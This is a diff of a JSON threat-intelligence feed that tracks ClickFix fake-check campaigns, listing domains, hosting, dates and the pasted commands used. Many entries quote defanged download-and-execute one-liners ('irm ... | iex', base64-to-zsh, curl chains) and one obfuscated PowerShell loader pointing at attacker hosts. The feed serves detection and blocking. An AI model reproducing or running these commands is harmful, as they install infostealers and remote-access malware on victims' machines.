@@ -5,7 +5,7 @@
   "short": "Fake checks that get victims to paste and run a command",
   "summary": "A fake CAPTCHA, browser update or error message, usually injected into a hacked legitimate website, copies a command to the clipboard and tells the victim to paste it into the Run dialog, a terminal or PowerShell. The command downloads and runs malware, typically an information stealer or a remote-access tool. Some campaigns fetch their next stage from a public blockchain so the hacked site never has to change."
  },
- "count": 5747,
+ "count": 5728,
  "indicators": [
   {
    "indicator": "06services.it",
@@ -1350,7 +1350,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-27",
-   "last_seen": "2026-12-21",
+   "last_seen": "2026-12-23",
    "last_online": "2026-12-23",
    "offline_since": null,
    "url": "https://14.225.220.29/",
@@ -1368,7 +1368,7 @@
      "host": "14.225.220.29",
      "status": "online",
      "first_seen": "2026-11-27",
-     "last_seen": "2026-12-21"
+     "last_seen": "2026-12-23"
     }
    ],
    "actor": "dprk",
@@ -10471,60 +10471,6 @@
    ]
   },
   {
-   "indicator": "abba-swede-dreamz.co.uk",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-12",
-   "last_seen": "2026-12-08",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://abba-swede-dreamz.co.uk/",
-   "brand": null,
-   "product": null,
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "188.114.97.3",
-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "188.114.97.3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-12-08"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "abba-swede-dreamz.co.uk",
-     "status": "online",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-12-08"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "(irm 'hxxps[:]//j7tracker[.]gb[.]net/prolivdante1/[id]')|iex",
-    "echo '[encoded]' | base64 -d | zsh",
-    "(irm 'hxxps[:]//github[.]pw/danteproliv1/[id]')|iex"
-   ],
-   "connects_to": [
-    "j7tracker.gb.net",
-    "entitlementcheck.pro",
-    "github.pw"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
    "indicator": "abcembreagem.com.br",
    "type": "domain",
    "category": "clickfix",
@@ -13800,56 +13746,6 @@
    "lure_from": []
   },
   {
-   "indicator": "adalartasimacilik.cyou",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-12",
-   "last_seen": "2026-11-13",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://adalartasimacilik.cyou/",
-   "brand": null,
-   "product": null,
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "172.67.186.200",
-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "172.67.186.200",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-13"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "adalartasimacilik.cyou",
-     "status": "online",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-13"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "(irm 'hxxps[:]//github[.]pw/danteproliv1/[id]')|iex"
-   ],
-   "connects_to": [
-    "github.pw"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
    "indicator": "adamconsultings.com",
    "type": "domain",
    "category": "clickfix",
@@ -15027,11 +14923,12 @@
    "actor_link": null,
    "commands": [
     "(irm 'hxxps[:]//j7tracker[.]gb[.]net/ben/[id]')|iex",
-    "(irm 'hxxps[:]//cloudflare-verlfy[.]com/ben/[id]')|iex",
-    "(irm 'hxxps[:]//cfverification[.]com/ben/[id]')|iex"
+    "(irm 'hxxps[:]//verification-code[.]com/ben/[id]')|iex",
+    "(irm 'hxxps[:]//cloudflare-verlfy[.]com/ben/[id]')|iex"
    ],
    "connects_to": [
     "j7tracker.gb.net",
+    "verification-code.com",
     "cloudflare-verlfy.com",
     "cfverification.com"
    ],
@@ -16920,62 +16817,6 @@
    ],
    "lure_from": [
     "workbrfr.com"
-   ]
-  },
-  {
-   "indicator": "ahmetlievdenevenakliye.cyou",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-12",
-   "last_seen": "2026-11-13",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://ahmetlievdenevenakliye.cyou/",
-   "brand": null,
-   "product": null,
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "188.114.97.3",
-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "188.114.97.3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-13"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "ahmetlievdenevenakliye.cyou",
-     "status": "online",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-13"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "echo '[encoded]' | base64 -d | zsh",
-    "cmd /c \"curl -sL hxxps[:]//worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "cmd /c \"curl -sL hxxps[:]//hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
-   ],
-   "connects_to": [
-    "entitlementcheck.pro",
-    "ocaoaooaevcian.com",
-    "worktogetherr.com",
-    "hotelcapodistella-elba.com",
-    "github.pw"
-   ],
-   "lure_from": [
-    "interseq.at"
    ]
   },
   {
@@ -20658,61 +20499,6 @@
    ]
   },
   {
-   "indicator": "alloffplan.ae",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-12",
-   "last_seen": "2026-11-13",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://alloffplan.ae/",
-   "brand": null,
-   "product": null,
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "188.114.96.3",
-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "188.114.96.3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-13"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "alloffplan.ae",
-     "status": "online",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-13"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "(irm 'hxxps[:]//j7tracker[.]gb[.]net/prolivdante1/[id]')|iex",
-    "irm 'hxxps[:]//prediyama[.]icu/[id]=[id]' | iex",
-    "irm 'hxxps[:]//prediyama[.]icu/GENERATERANDOMHASH16"
-   ],
-   "connects_to": [
-    "prediyama.icu",
-    "j7tracker.gb.net",
-    "lmabagas.com",
-    "github.pw"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
    "indicator": "allopizzapluslonguenesse.fr",
    "type": "domain",
    "category": "clickfix",
@@ -20776,10 +20562,10 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-10",
-   "last_seen": "2026-12-22",
+   "last_seen": "2026-12-23",
    "last_online": "2026-12-23",
    "offline_since": null,
-   "url": "https://alloyspectrum.com/",
+   "url": "http://alloyspectrum.com/",
    "brand": null,
    "product": null,
    "hosting": "Vultr",
@@ -27073,61 +26859,6 @@
    ]
   },
   {
-   "indicator": "appampalace.com",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-12",
-   "last_seen": "2026-11-13",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://appampalace.com/",
-   "brand": null,
-   "product": null,
-   "hosting": "Hostinger",
-   "dns": "parity.domains",
-   "ip": "2a02:4780:84:41a2:f375:dee9:6482:95fb",
-   "asn": "AS47583",
-   "org": "AS-HOSTINGER Hostinger International Limited, CY",
-   "country": "CY",
-   "ips": [
-    {
-     "ip": "2a02:4780:84:41a2:f375:dee9:6482:95fb",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-13"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "appampalace.com",
-     "status": "online",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-13"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "(irm 'hxxp[:]//hagosuro[.]lc/dantestraff18/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex",
-    "irm 'hxxps[:]//prediyama[.]icu/[id]=[id]' | iex",
-    "irm 'hxxps[:]//prediyama[.]icu/b-gnOd5Deq_v6HP-=[id]' | iex;"
-   ],
-   "connects_to": [
-    "hagosuro.lc",
-    "prediyama.icu",
-    "j7tracker.gb.net",
-    "github.pw"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
    "indicator": "appartamentibonoli.it",
    "type": "domain",
    "category": "clickfix",
@@ -28458,7 +28189,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-11-14",
-   "last_seen": "2026-12-22",
+   "last_seen": "2026-12-23",
    "last_online": "2026-12-23",
    "offline_since": null,
    "url": "https://arcexploration.com.au/",
@@ -29353,62 +29084,6 @@
     "ncheck-brows.beer",
     "id-verfied.boats",
     "codes.caffe-img.com"
-   ]
-  },
-  {
-   "indicator": "armenmartirosyan.com",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-12",
-   "last_seen": "2026-12-21",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://armenmartirosyan.com/",
-   "brand": null,
-   "product": null,
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "172.67.168.69",
-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "172.67.168.69",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-12-21"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "armenmartirosyan.com",
-     "status": "online",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-12-21"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "(irm 'hxxps[:]//j7tracker[.]gb[.]net/prolivdante1/[id]')|iex",
-    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null",
-    "echo '[encoded]' | base64 -d | zsh"
-   ],
-   "connects_to": [
-    "j7tracker.gb.net",
-    "xorados.com",
-    "trek-72.com",
-    "github.pw",
-    "entitlementcheck.pro"
-   ],
-   "lure_from": [
-    "interseq.at"
    ]
   },
   {
@@ -31696,7 +31371,7 @@
    "dns": "Namecheap",
    "ip": "63.250.43.12",
    "asn": "AS22612",
-   "org": "NAMECHEAP-NET - Namecheap, Inc., US",
+   "org": "Namecheap, Inc.",
    "country": "US",
    "ips": [
     {
@@ -35662,68 +35337,6 @@
    ]
   },
   {
-   "indicator": "avcilartasimacilik.cyou",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-12",
-   "last_seen": "2026-12-21",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://avcilartasimacilik.cyou/",
-   "brand": null,
-   "product": null,
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "188.114.97.3",
-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "188.114.97.3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-12-20",
-     "last_seen": "2026-12-21"
-    },
-    {
-     "ip": "2a06:98c1:3120::3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-13"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "avcilartasimacilik.cyou",
-     "status": "online",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-12-21"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "echo '[encoded]' | base64 -d | zsh",
-    "cmd /c \"curl -sL hxxps[:]//worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "(irm 'hxxps[:]//github[.]pw/danteproliv1/[id]')|iex"
-   ],
-   "connects_to": [
-    "entitlementcheck.pro",
-    "worktogetherr.com",
-    "ocaoaooaevcian.com",
-    "github.pw"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
    "indicator": "avellano.com.co",
    "type": "domain",
    "category": "clickfix",
@@ -36105,84 +35718,6 @@
     "codes.browse-cdn.beer",
     "jjjducodes.beer",
     "browse-cloud.codes"
-   ]
-  },
-  {
-   "indicator": "awkwardmedia.ca",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Phishing page",
-   "status": "online",
-   "first_seen": "2026-10-26",
-   "last_seen": "2026-12-22",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://www.gemsy.awkwardmedia.ca/",
-   "brand": null,
-   "product": null,
-   "hosting": "Newfold (Bluehost / HostGator)",
-   "dns": "Newfold",
-   "ip": "50.87.171.226",
-   "asn": "AS46606",
-   "org": "UNIFIEDLAYER-AS-1 - Unified Layer, US",
-   "country": "US",
-   "ips": [
-    {
-     "ip": "50.87.171.226",
-     "asn": "AS46606",
-     "org": "UNIFIEDLAYER-AS-1 - Unified Layer, US",
-     "first_seen": "2026-10-26",
-     "last_seen": "2026-12-22"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "jewels.awkwardmedia.ca",
-     "status": "online",
-     "first_seen": "2026-10-26",
-     "last_seen": "2026-11-03"
-    },
-    {
-     "host": "kavhome.awkwardmedia.ca",
-     "status": "online",
-     "first_seen": "2026-12-01",
-     "last_seen": "2026-12-04"
-    },
-    {
-     "host": "www.gemsy.awkwardmedia.ca",
-     "status": "online",
-     "first_seen": "2026-12-20",
-     "last_seen": "2026-12-22"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex;"
-   ],
-   "connects_to": [
-    "browse-gh-codes.beer",
-    "ncheck-brows.beer",
-    "ld-me.cfd",
-    "codes-veri.beer",
-    "olnet.sbs",
-    "oznret.sbs",
-    "cf-com.sbs",
-    "leqwithip12.top",
-    "cf.api-web-point.sbs",
-    "codes.browse-cdn.beer"
-   ],
-   "lure_from": [
-    "makeverizyjar.info",
-    "interseq.at",
-    "browse-nnccodes.beer",
-    "browse-cloud.codes",
-    "codes.caffe-img.com",
-    "img-codes-cloude.info"
    ]
   },
   {
@@ -37888,76 +37423,6 @@
     "5zndemdb.bossbeyhub.click"
    ],
    "lure_from": []
-  },
-  {
-   "indicator": "bakirkoytasimacilik.cyou",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-12",
-   "last_seen": "2026-12-22",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://bakirkoytasimacilik.cyou/",
-   "brand": null,
-   "product": null,
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "104.21.67.25",
-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "104.21.67.25",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-13",
-     "last_seen": "2026-12-22"
-    },
-    {
-     "ip": "172.67.211.146",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-14"
-    },
-    {
-     "ip": "2606:4700:3034::ac43:d392",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-13",
-     "last_seen": "2026-11-14"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "bakirkoytasimacilik.cyou",
-     "status": "online",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-12-22"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null",
-    "echo '[encoded]' | base64 -d | zsh",
-    "(irm 'hxxps[:]//j7tracker[.]gb[.]net/dan_proliv/[id]')|iex"
-   ],
-   "connects_to": [
-    "xorados.com",
-    "trek-72.com",
-    "github.pw",
-    "entitlementcheck.pro",
-    "j7tracker.gb.net"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
   },
   {
    "indicator": "baladna-fs.com",
@@ -42086,10 +41551,10 @@
    "lure_from": [
     "umttlsche01.cc",
     "reptllsch01.cc",
+    "ddnchecf36.cc",
+    "ddnchecf33.cc",
     "govrobczxc.cc",
-    "fudcomcheck.art",
-    "fcdnbovres.cc",
-    "webrtwtre22.cc"
+    "fudcomcheck.art"
    ]
   },
   {
@@ -49353,61 +48818,6 @@
    ]
   },
   {
-   "indicator": "blindagemtrabalhista.com.br",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-12",
-   "last_seen": "2026-11-15",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://blindagemtrabalhista.com.br/",
-   "brand": null,
-   "product": null,
-   "hosting": "- Brasil Cloud Servicos de Computacao em Nuvem Ltda",
-   "dns": "brasilwork.com.br",
-   "ip": "177.131.141.33",
-   "asn": "AS270797",
-   "org": "AS270797 - Brasil Cloud Servicos de Computacao em Nuvem Ltda, BR",
-   "country": "BR",
-   "ips": [
-    {
-     "ip": "177.131.141.33",
-     "asn": "AS270797",
-     "org": "AS270797 - Brasil Cloud Servicos de Computacao em Nuvem Ltda, BR",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-15"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "blindagemtrabalhista.com.br",
-     "status": "online",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-15"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "(irm 'hxxps[:]//lepafonso[.]bz/dantestraff2929/[id]' -UserAgent 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36' -Headers @{'X-WUA'='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36'} -TimeoutSec 45)|iex",
-    "(irm 'hxxps[:]//lepafonso[.]bz/proliv_dante/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|&('i'+'e'+'x')",
-    "irm 'hxxps[:]//prediyama[.]icu/kX4Wd5kaxBOLS76x=[id]' | iex;"
-   ],
-   "connects_to": [
-    "lepafonso.bz",
-    "prediyama.icu",
-    "holodeo.net",
-    "github.pw"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
    "indicator": "blk.com.lb",
    "type": "domain",
    "category": "clickfix",
@@ -50646,72 +50056,6 @@
     "dns-api.org"
    ],
    "lure_from": []
-  },
-  {
-   "indicator": "blythwyattbudd.co.uk",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-12",
-   "last_seen": "2026-12-22",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://blythwyattbudd.co.uk/",
-   "brand": null,
-   "product": null,
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "188.114.96.3",
-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "188.114.96.3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-12-20",
-     "last_seen": "2026-12-22"
-    },
-    {
-     "ip": "188.114.97.3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-13"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "blythwyattbudd.co.uk",
-     "status": "online",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-12-22"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "echo '[encoded]' | base64 -d | zsh",
-    "(irm 'hxxps[:]//j7tracker[.]gb[.]net/prolivdante1/[id]')|iex",
-    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null"
-   ],
-   "connects_to": [
-    "j7tracker.gb.net",
-    "entitlementcheck.pro",
-    "ocaoaooaevcian.com",
-    "xorados.com",
-    "trek-72.com",
-    "worktogetherr.com",
-    "github.pw",
-    "hotelcapodistella-elba.com"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
   },
   {
    "indicator": "bmg-manar.de",
@@ -52659,8 +52003,8 @@
    "actor_link": null,
    "commands": [
     "(irm 'hxxp[:]//hagosuro[.]lc/dantestraff18/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex",
-    "(irm 'hxxps[:]//lepafonso[.]bz/dantestraff2929/[id]' -UserAgent 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36' -Headers @{'X-WUA'='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36'} -TimeoutSec 45)|iex",
-    "irm 'hxxps[:]//prediyama[.]icu/[id]=[id]' | iex"
+    "irm 'hxxps[:]//prediyama[.]icu/[id]=[id]' | iex",
+    "(irm 'hxxps[:]//lepafonso[.]bz/dantestraff2929/[id]' -UserAgent 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36' -Headers @{'X-WUA'='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36'} -TimeoutSec 45)|iex"
    ],
    "connects_to": [
     "hagosuro.lc",
@@ -57014,7 +56358,7 @@
    "role": "Redirector",
    "status": "offline",
    "first_seen": "2026-10-24",
-   "last_seen": "2026-12-22",
+   "last_seen": "2026-12-23",
    "last_online": "2026-12-21",
    "offline_since": "2026-12-21",
    "url": "https://bv2000.com.pk/",
@@ -59891,62 +59235,6 @@
    "lure_from": []
   },
   {
-   "indicator": "canakkaleevdennakliyateve.com.tr",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-12",
-   "last_seen": "2026-11-13",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://canakkaleevdennakliyateve.com.tr/",
-   "brand": null,
-   "product": null,
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "104.21.64.76",
-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "104.21.64.76",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-13"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "canakkaleevdennakliyateve.com.tr",
-     "status": "online",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-13"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null",
-    "echo '[encoded]' | base64 -d | zsh",
-    "(irm 'hxxps[:]//j7tracker[.]gb[.]net/dan_proliv/[id]')|iex"
-   ],
-   "connects_to": [
-    "xorados.com",
-    "trek-72.com",
-    "entitlementcheck.pro",
-    "j7tracker.gb.net",
-    "github.pw"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
    "indicator": "canakkaleweb-tasarim.cyou",
    "type": "domain",
    "category": "clickfix",
@@ -60002,56 +59290,6 @@
     "j7tracker.gb.net",
     "prediyama.icu",
     "entitlementcheck.pro"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
-   "indicator": "canariasbitcoin.es",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-19",
-   "last_seen": "2026-11-22",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://canariasbitcoin.es/",
-   "brand": null,
-   "product": null,
-   "hosting": "STRATO Strato GmbH",
-   "dns": "rzone.de",
-   "ip": "2a01:238:20a:202:1074::",
-   "asn": "AS6724",
-   "org": "STRATO Strato GmbH, DE",
-   "country": "DE",
-   "ips": [
-    {
-     "ip": "2a01:238:20a:202:1074::",
-     "asn": "AS6724",
-     "org": "STRATO Strato GmbH, DE",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-22"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "canariasbitcoin.es",
-     "status": "online",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-22"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "(irm 'hxxps[:]//j7tracker[.]gb[.]net/8pchkbdes5/[id]')|iex"
-   ],
-   "connects_to": [
-    "j7tracker.gb.net"
    ],
    "lure_from": [
     "interseq.at"
@@ -64492,7 +63730,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-12-20",
-   "last_seen": "2026-12-22",
+   "last_seen": "2026-12-23",
    "last_online": "2026-12-23",
    "offline_since": null,
    "url": "https://www.cclive.in/",
@@ -64955,7 +64193,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-11",
-   "last_seen": "2026-12-22",
+   "last_seen": "2026-12-23",
    "last_online": "2026-12-23",
    "offline_since": null,
    "url": "https://cedarsolutionsinc.com/",
@@ -65164,15 +64402,15 @@
    "actor_link": null,
    "commands": [
     "echo '[encoded]' | base64 -d | zsh",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'codes-veri[.]beer/[id]'|iex"
+    "powershell \"$oi=@(3)[0]; $item='';filter _eilr{try{&('Invoke=-Expression'-replace'^([^=]*)=(.*)$','$1$2') $($a={$input}; &('In'+'voke-'+'RestMethod') $(for(){'chueohoe[.]com/h';break})|& $a)}finally{}};@(0)|_eilr\"",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "entitlementcheck.pro",
+    "chueohoe.com",
     "ocaoaooaevcian.com",
     "browse-gh-codes.beer",
     "codes-veri.beer",
-    "chueohoe.com",
     "browser.older-codes.beer",
     "cloflare-codes.beer",
     "worktogetherr.com",
@@ -78679,65 +77917,6 @@
    "lure_from": []
   },
   {
-   "indicator": "countrysideflorence.com",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-01",
-   "last_seen": "2026-11-01",
-   "last_online": "2026-12-23",
-   "offline_since": null,
-   "url": "https://www.countrysideflorence.com/",
-   "brand": null,
-   "product": null,
-   "hosting": "ASN Aruba S.p.A.",
-   "dns": "technorail.com",
-   "ip": "89.46.104.32",
-   "asn": "AS31034",
-   "org": "ARUBA-ASN Aruba S.p.A., IT",
-   "country": "IT",
-   "ips": [
-    {
-     "ip": "89.46.104.32",
-     "asn": "AS31034",
-     "org": "ARUBA-ASN Aruba S.p.A., IT",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "www.countrysideflorence.com",
